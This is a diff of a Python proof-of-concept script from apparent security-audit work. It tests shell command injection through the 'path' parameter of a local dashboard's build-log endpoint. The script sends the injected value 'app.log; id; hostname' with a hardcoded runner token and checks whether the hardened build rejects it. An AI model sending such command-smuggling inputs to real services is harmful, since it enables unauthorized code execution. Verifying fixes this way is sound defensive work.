@@ -1,39 +1,34 @@
-"""PoC A03: Injection - shell command injection through the build-log path.
+"""PoC A03 (F-07): Injection - shell command injection in the build-log path.
 
-The /api/runner/logs endpoint interpolates the `path` query parameter into a
-`tail` shell command. A plugin running inside the runner (placed there by the
-A06 traversal or A08 swap) can inject shell metacharacters and execute
-arbitrary commands in the runner container. This PoC injects from the
-"outside" (as the runner itself would) and proves code execution.
+`/api/runner/logs` interpolates the `path` parameter into a `tail` shell
+command, so a runner-side caller can inject shell metacharacters and run
+commands in the dashboard container. The hardened build allowlists the name
+and reads the file in-process, so the payload is rejected with HTTP 400.
 """
 
 from __future__ import annotations
 
-import json
 import urllib.parse
-import urllib.request
 
-BASE = "http://127.0.0.1:8080"
-TOKEN = "svc-ci-static-token-0001"
+import _poc
 
-
-def runner_logs(path: str) -> dict:
-    url = f"{BASE}/api/runner/logs?path={urllib.parse.quote(path, safe='')}"
-    req = urllib.request.Request(url, headers={"X-Runner-Token": TOKEN})
-    with urllib.request.urlopen(req, timeout=10) as resp:
-        return json.load(resp)
+PAYLOAD = "app.log; id; hostname"
 
 
 def main() -> None:
-    payload = "app.log; id; hostname"
-    result = runner_logs(payload)
-    output = result["log"]
-    print(f"injected payload: {payload!r}")
-    print(f"command output (first 300 chars):\n{output[:300]}")
-    assert "uid=" in output and "gid=" in output, (
-        "command did not execute - PoC failed"
+    _poc.banner("A03: request a build log with an injected command")
+    query = urllib.parse.quote(PAYLOAD, safe="")
+    status, body = _poc.call(
+        "GET", f"{_poc.DASHBOARD}/api/runner/logs?path={query}",
+        headers={"X-Runner-Token": _poc.STATIC_RUNNER_TOKEN},
     )
-    print("PoC A03: shell command injection via log path: SUCCESS")
+    print(f"payload: {PAYLOAD!r} -> HTTP {status}")
+    output = body.get("log", "") if isinstance(body, dict) else str(body)
+    print(f"response (first 300 chars):\n{output[:300]}")
+
+    if "uid=" in output and "gid=" in output:
+        _poc.succeed("injected command executed in the runner-facing endpoint")
+    _poc.blocked("no command output; the log path was rejected or read safely")
 
 
 if __name__ == "__main__":
